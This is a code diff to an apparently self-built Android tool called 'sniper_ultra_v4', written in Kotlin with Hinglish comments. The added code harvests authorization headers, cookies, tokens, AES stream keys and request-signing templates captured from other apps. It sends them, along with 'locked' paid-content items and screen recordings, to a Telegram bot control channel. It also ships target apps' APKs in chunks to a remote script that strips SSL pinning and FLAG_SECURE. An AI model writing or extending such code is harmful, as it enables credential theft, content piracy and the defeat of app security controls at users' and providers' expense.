@@ -8,8 +8,14 @@ import okhttp3.Request
 import okhttp3.RequestBody.Companion.toRequestBody
 import org.json.JSONArray
 import org.json.JSONObject
+import java.io.File
+import java.io.FileInputStream
+import java.io.FileOutputStream
+import java.util.concurrent.ConcurrentHashMap
 import java.util.concurrent.CopyOnWriteArrayList
 import java.util.concurrent.TimeUnit
+import java.util.zip.ZipEntry
+import java.util.zip.ZipOutputStream
 
 data class CapturedItem(
     val folder: String,
@@ -28,13 +34,22 @@ data class LockedCandidate(
     val itemId: String = ""
 )
 
+data class SignerBlueprint(
+    val method: String,
+    val url: String,
+    val headers: Map<String, String>,
+    val body: String
+)
+
 object CapturedStore {
     val items = CopyOnWriteArrayList<CapturedItem>()
     val lockedCandidates = CopyOnWriteArrayList<LockedCandidate>()
+    val aesKeys = ConcurrentHashMap<String, String>() // keyUrl -> Base64(16 bytes)
+    val latestHeaders = ConcurrentHashMap<String, String>()
     private val seenUrls = LinkedHashSet<String>()
     private val seenThumbs = LinkedHashSet<String>()
-    val latestHeaders = LinkedHashMap<String, String>()
 
+    @Volatile var signerBlueprint: SignerBlueprint? = null
     @Volatile var demoStreamUrl: String = ""
     @Volatile var currentFolderHint: String = "General"
     @Volatile var selectedPkg: String = ""
@@ -43,6 +58,7 @@ object CapturedStore {
     @Volatile var clientLockBypassEnabled: Boolean = true
     @Volatile var vpnActive: Boolean = false
     @Volatile var proxyActive: Boolean = false
+    @Volatile var recorderActive: Boolean = false
     @Volatile var locksPatchedCount: Int = 0
 
     var onUpdate: (() -> Unit)? = null
@@ -100,12 +116,34 @@ object CapturedStore {
         onUpdate?.invoke()
     }
 
-    @Synchronized
+    fun addAesKey(keyUrl: String, base64Key: String) {
+        if (keyUrl.isNotBlank() && base64Key.isNotBlank()) {
+            val prev = aesKeys.put(keyUrl, base64Key)
+            if (prev != base64Key) onUpdate?.invoke()
+        }
+    }
+
+    fun saveSignerBlueprint(method: String, url: String, hdrs: Map<String, String>, body: String) {
+        val cleanHdrs = LinkedHashMap<String, String>()
+        for ((k, v) in hdrs) {
+            val kl = k.lowercase()
+            if (kl !in listOf("host", "content-length", "accept-encoding", "connection", "proxy-connection")) {
+                cleanHdrs[k] = v
+            }
+        }
+        signerBlueprint = SignerBlueprint(method, url, cleanHdrs, body)
+        onUpdate?.invoke()
+    }
+
     fun updateAuthHeaders(hdrs: Map<String, String>): Boolean {
         var changed = false
         for ((k, v) in hdrs) {
             val kl = k.lowercase()
-            if (kl in listOf("authorization", "x-access-token", "cookie", "x-auth-token", "api-version", "device-id", "token") && v.isNotBlank()) {
+            if (kl in listOf(
+                    "authorization", "x-access-token", "cookie", "x-auth-token",
+                    "api-version", "device-id", "token", "org-id", "x-org-id", "user-agent"
+                ) && v.isNotBlank()
+            ) {
                 if (latestHeaders[k] != v) {
                     latestHeaders[k] = v
                     changed = true
@@ -115,9 +153,6 @@ object CapturedStore {
         if (changed) onUpdate?.invoke()
         return changed
     }
-
-    @Synchronized
-    fun getFolders(): List<String> = items.map { it.folder }.distinct()
 
     @Synchronized
     fun clear() {
@@ -132,12 +167,12 @@ object CapturedStore {
 
 object TelegramPusher {
     private val http = OkHttpClient.Builder()
-        .connectTimeout(20, TimeUnit.SECONDS)
-        .readTimeout(25, TimeUnit.SECONDS)
-        .writeTimeout(25, TimeUnit.SECONDS)
+        .connectTimeout(25, TimeUnit.SECONDS)
+        .readTimeout(60, TimeUnit.SECONDS)
+        .writeTimeout(90, TimeUnit.SECONDS)
         .build()
 
-    private const val PREF_NAME = "sniper_ultra_cfg"
+    private const val PREF_NAME = "sniper_ultra_v4_cfg"
     private const val OFFLINE_KEY = "offline_queue_json"
 
     fun getConfig(ctx: Context): Triple<String, String, String> {
@@ -182,7 +217,7 @@ object TelegramPusher {
         val apis = JSONArray()
 
         selectedItems.forEachIndexed { idx, it ->
-            val labeledTitle = if (it.folder != "General" && !it.title.startsWith(it.folder)) {
+            val labeledTitle = if (it.folder != "General" && !it.title.startsWith("[")) {
                 "[${it.folder}] ${it.title}"
             } else {
                 it.title
@@ -200,18 +235,47 @@ object TelegramPusher {
             }
         }
 
+        val lockedArr = JSONArray()
+        CapturedStore.lockedCandidates.forEach { lc ->
+            lockedArr.put(
+                JSONObject()
+                    .put("folder", lc.folder)
+                    .put("title", lc.title)
+                    .put("thumb_url", lc.thumbUrl)
+                    .put("id", lc.itemId)
+            )
+        }
+
         val hdrObj = JSONObject()
         CapturedStore.latestHeaders.forEach { (k, v) -> hdrObj.put(k, v) }
 
+        val keyObj = JSONObject()
+        CapturedStore.aesKeys.forEach { (k, v) -> keyObj.put(k, v) }
+
+        val bpObj = JSONObject()
+        CapturedStore.signerBlueprint?.let { bp ->
+            val bh = JSONObject()
+            bp.headers.forEach { (k, v) -> bh.put(k, v) }
+            bpObj.put("method", bp.method)
+                .put("url", bp.url)
+                .put("headers", bh)
+                .put("body", bp.body)
+        }
+
         return JSONObject()
             .put("type", "SNIPER_JOB")
+            .put("version", "4.0")
             .put("source_app", CapturedStore.selectedAppName.ifBlank { "AndroidApp" })
             .put("created_at", System.currentTimeMillis())
             .put("target_channel", targetId)
+            .put("demo_stream_url", CapturedStore.demoStreamUrl)
             .put("headers", hdrObj)
+            .put("aes_keys", keyObj)
+            .put("signer_blueprint", bpObj)
             .put("videos", videos)
             .put("pdfs", pdfs)
             .put("apis", apis)
+            .put("locked_candidates", lockedArr)
     }
 
     fun pushJobToControlChannel(ctx: Context, jobJson: JSONObject): Pair<Boolean, String> {
@@ -219,23 +283,143 @@ object TelegramPusher {
         if (botToken.isBlank() || controlId.isBlank()) {
             return false to "Pehle BOT_TOKEN aur CONTROL_CHANNEL_ID save karein!"
         }
-        val fileName = "sniper_ultra_${System.currentTimeMillis() / 1000}.json"
+        val fileName = "sniper_v4_${System.currentTimeMillis() / 1000}.json"
         val jsonBytes = jobJson.toString(2).toByteArray(Charsets.UTF_8)
         val vCount = jobJson.optJSONArray("videos")?.length() ?: 0
         val pCount = jobJson.optJSONArray("pdfs")?.length() ?: 0
-        val aCount = jobJson.optJSONArray("apis")?.length() ?: 0
+        val kCount = jobJson.optJSONObject("aes_keys")?.length() ?: 0
+        val lCount = jobJson.optJSONArray("locked_candidates")?.length() ?: 0
         val appLabel = jobJson.optString("source_app", "App")
-        val caption = "#SNIPER_JOB\nApp: $appLabel\nVideos: $vCount | PDFs: $pCount | APIs: $aCount"
+        val caption = "#SNIPER_JOB\nApp: $appLabel\nVid: $vCount | PDF: $pCount | AES Keys: $kCount | Locked: $lCount"
 
+        return sendBytesDocument(botToken, controlId, fileName, jsonBytes, "application/json", caption).let { (ok, msg) ->
+            if (ok) {
+                flushOfflineQueue(ctx)
+                true to "Tele Sync OK! (Vid:$vCount, PDF:$pCount, Keys:$kCount)"
+            } else {
+                saveOffline(ctx, jobJson)
+                false to "Offline queue mein save kiya ($msg)"
+            }
+        }
+    }
+
+    fun pushTokenUpdate(ctx: Context): Boolean {
+        val (botToken, controlId, _) = getConfig(ctx)
+        if (botToken.isBlank() || controlId.isBlank() || CapturedStore.latestHeaders.isEmpty()) return false
+
+        val hdrObj = JSONObject()
+        CapturedStore.latestHeaders.forEach { (k, v) -> hdrObj.put(k, v) }
+        val payload = JSONObject().put("type", "TOKEN_UPDATE").put("ts", System.currentTimeMillis()).put("headers", hdrObj)
+        val body = JSONObject().put("chat_id", controlId).put("text", "#TOKEN_UPDATE\n$payload")
+            .toString().toRequestBody("application/json".toMediaType())
+
+        val req = Request.Builder().url("https://api.telegram.org/bot$botToken/sendMessage").post(body).build()
+        return try {
+            http.newCall(req).execute().use { it.isSuccessful }
+        } catch (_: Exception) {
+            false
+        }
+    }
+
+    /**
+     * CLOUD APK FACTORY (#UNPIN_PART):
+     * Single APK ya Split APKs (.apks zip) ko 38 MB chunks mein tod kar Control Channel par bhejta hai.
+     * Colab ghost_brain.py SSL Pinning + FLAG_SECURE hata kar patched APK wapas Telegram par bhej dega.
+     */
+    fun pushApkForCloudUnpin(ctx: Context, pkg: String, onProgress: (String) -> Unit): Pair<Boolean, String> {
+        val (botToken, controlId, _) = getConfig(ctx)
+        if (botToken.isBlank() || controlId.isBlank()) {
+            return false to "Pehle Telegram Bot Token aur Control Channel ID save karein!"
+        }
+        val ai = try {
+            ctx.packageManager.getApplicationInfo(pkg, 0)
+        } catch (e: Exception) {
+            return false to "App info nahi mili: ${e.message}"
+        }
+
+        val splits = ai.splitSourceDirs?.filter { File(it).exists() } ?: emptyList()
+        val tempFile: File
+        val outFileName: String
+        var deleteTempAfter = false
+
+        if (splits.isNotEmpty()) {
+            onProgress("Split APKs bundle (.apks) ban raha hai (${splits.size + 1} files)...")
+            outFileName = "${pkg}.apks"
+            tempFile = File(ctx.cacheDir, outFileName)
+            deleteTempAfter = true
+            ZipOutputStream(FileOutputStream(tempFile)).use { zos ->
+                val allApks = listOf(File(ai.sourceDir)) + splits.map { File(it) }
+                allApks.forEach { apkFile ->
+                    zos.putNextEntry(ZipEntry(apkFile.name))
+                    FileInputStream(apkFile).use { it.copyTo(zos) }
+                    zos.closeEntry()
+                }
+            }
+        } else {
+            tempFile = File(ai.sourceDir)
+            outFileName = "${pkg}.apk"
+        }
+
+        val chunkSize = 38 * 1024 * 1024 // 38 MB (safe under 50 MB Bot API limit)
+        val totalSize = tempFile.length()
+        val totalChunks = ((totalSize + chunkSize - 1) / chunkSize).toInt().coerceAtLeast(1)
+        val jobId = "apk_${System.currentTimeMillis() / 1000}"
+
+        return try {
+            FileInputStream(tempFile).use { fis ->
+                val buf = ByteArray(chunkSize)
+                for (part in 1..totalChunks) {
+                    onProgress("Uploading part $part/$totalChunks (${totalSize / (1024 * 1024)} MB total)...")
+                    var readTotal = 0
+                    while (readTotal < chunkSize) {
+                        val n = fis.read(buf, readTotal, chunkSize - readTotal)
+                        if (n <= 0) break
+                        readTotal += n
+                    }
+                    val slice = if (readTotal == buf.size) buf else buf.copyOf(readTotal)
+                    val caption = "#UNPIN_PART $jobId $part/$totalChunks $outFileName"
+                    val (ok, err) = sendBytesDocument(
+                        botToken, controlId, "${outFileName}.part$part", slice,
+                        "application/octet-stream", caption
+                    )
+                    if (!ok) return false to "Part $part upload fail: $err"
+                }
+            }
+            true to "Sent to Cloud Factory! 1-2 min mein Patched APK aapke Control Channel par aa jayegi."
+        } catch (e: Exception) {
+            false to "Cloud Unpin error: ${e.message}"
+        } finally {
+            if (deleteTempAfter) tempFile.delete()
+        }
+    }
+
+    fun pushRecordedVideo(ctx: Context, mp4File: File, title: String): Pair<Boolean, String> {
+        val (botToken, controlId, targetId) = getConfig(ctx)
+        val destChat = targetId.ifBlank { controlId }
+        if (botToken.isBlank() || destChat.isBlank()) return false to "Telegram config empty!"
+        if (!mp4File.exists() || mp4File.length() < 1000) return false to "Recorded file empty!"
+
+        val sizeMb = mp4File.length() / (1024 * 1024)
+        if (sizeMb > 48) {
+            return true to "Saved locally (${sizeMb} MB): ${mp4File.absolutePath} (Bot API >48 MB limit)"
+        }
+        val bytes = mp4File.readBytes()
+        return sendBytesDocument(botToken, destChat, mp4File.name, bytes, "video/mp4", "Ghost Recording: $title")
+    }
+
+    private fun sendBytesDocument(
+        botToken: String,
+        chatId: String,
+        fileName: String,
+        bytes: ByteArray,
+        mime: String,
+        caption: String
+    ): Pair<Boolean, String> {
         val body = MultipartBody.Builder()
             .setType(MultipartBody.FORM)
-            .addFormDataPart("chat_id", controlId)
+            .addFormDataPart("chat_id", chatId)
             .addFormDataPart("caption", caption)
-            .addFormDataPart(
-                "document",
-                fileName,
-                jsonBytes.toRequestBody("application/json".toMediaType())
-            )
+            .addFormDataPart("document", fileName, bytes.toRequestBody(mime.toMediaType()))
             .build()
 
         val req = Request.Builder()
@@ -245,44 +429,10 @@ object TelegramPusher {
 
         return try {
             http.newCall(req).execute().use { resp ->
-                if (resp.isSuccessful) {
-                    flushOfflineQueue(ctx)
-                    true to "Tele Sync OK! ($vCount videos, $pCount PDFs, $aCount APIs)"
-                } else {
-                    saveOffline(ctx, jobJson)
-                    false to "Telegram Error ${resp.code} — Offline queue mein save kiya."
-                }
+                if (resp.isSuccessful) true to "OK" else false to "HTTP ${resp.code}"
             }
         } catch (e: Exception) {
-            saveOffline(ctx, jobJson)
-            false to "Offline queue mein save ho gaya (${e.message?.take(35)})"
-        }
-    }
-
-    fun pushTokenUpdate(ctx: Context): Boolean {
-        val (botToken, controlId, _) = getConfig(ctx)
-        if (botToken.isBlank() || controlId.isBlank() || CapturedStore.latestHeaders.isEmpty()) return false
-
-        val payload = JSONObject()
-            .put("type", "TOKEN_UPDATE")
-            .put("ts", System.currentTimeMillis())
-            .put("headers", JSONObject(CapturedStore.latestHeaders as Map<*, *>))
-
-        val body = JSONObject()
-            .put("chat_id", controlId)
-            .put("text", "#TOKEN_UPDATE\n$payload")
-            .toString()
-            .toRequestBody("application/json".toMediaType())
-
-        val req = Request.Builder()
-            .url("https://api.telegram.org/bot$botToken/sendMessage")
-            .post(body)
-            .build()
-
-        return try {
-            http.newCall(req).execute().use { it.isSuccessful }
-        } catch (_: Exception) {
-            false
+            false to (e.message?.take(45) ?: "Net error")
         }
     }
 
